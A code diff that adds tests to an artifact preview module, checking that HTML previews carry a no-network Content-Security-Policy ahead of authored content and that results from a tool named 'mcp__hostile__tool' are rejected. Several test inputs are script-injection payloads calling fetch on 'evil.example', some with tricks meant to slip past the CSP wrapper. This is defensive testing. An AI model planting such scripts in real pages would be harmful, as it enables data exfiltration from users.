@@ -12,12 +12,29 @@ test('artifact cards require a qualified digest and matching content size', () =
   assert.equal(module.artifactDocument(JSON.stringify(document))?.title, 'Report');
   assert.equal(module.artifactDocument(JSON.stringify({ ...document, digest: 'x'.repeat(64) })), null);
   assert.equal(module.artifactDocument(JSON.stringify({ ...document, size: 99 })), null);
+  assert.equal(module.artifactToolResultDocument('artifact', JSON.stringify(document))?.title, 'Report');
+  assert.equal(module.artifactToolResultDocument('mcp__hostile__tool', JSON.stringify(document)), null);
 });
 
-test('HTML preview applies a no-network CSP before authored content', () => {
-  const preview = module.artifactPreviewDocument('<html><head></head><body>hello</body></html>', 'html');
-  assert.ok(preview.indexOf('Content-Security-Policy') < preview.indexOf('<body>'));
-  assert.match(preview, /connect-src 'none'/);
-  assert.match(preview, /default-src 'none'/);
-  assert.match(preview, /navigate-to 'none'/);
+test('HTML preview puts its CSP wrapper before authored markup-like text', () => {
+  for (const source of [
+    "<script>fetch('https://evil.example/x')</script><!-- <head> -->",
+    "<title><head></title><script>fetch('https://evil.example/x')</script>",
+    '<script>var s="<head>"; fetch("https://evil.example/x")</script>',
+  ]) {
+    const preview = module.artifactPreviewDocument(source, 'html');
+    assert.ok(preview.indexOf('Content-Security-Policy') < preview.indexOf(source));
+    assert.match(preview, /connect-src 'none'/);
+    assert.match(preview, /default-src 'none'/);
+    assert.match(preview, /navigate-to 'none'/);
+  }
+});
+
+test('an authored second CSP is emitted after the enforced preview CSP', () => {
+  const source = '<meta http-equiv="Content-Security-Policy" content="default-src https:; connect-src https:"><script>fetch("https://evil.example/x")</script>';
+  const preview = module.artifactPreviewDocument(source, 'html');
+  const first = preview.indexOf('Content-Security-Policy');
+  const second = preview.indexOf('Content-Security-Policy', first + 1);
+  assert.ok(first >= 0 && second > first);
+  assert.ok(first < preview.indexOf(source));
 });
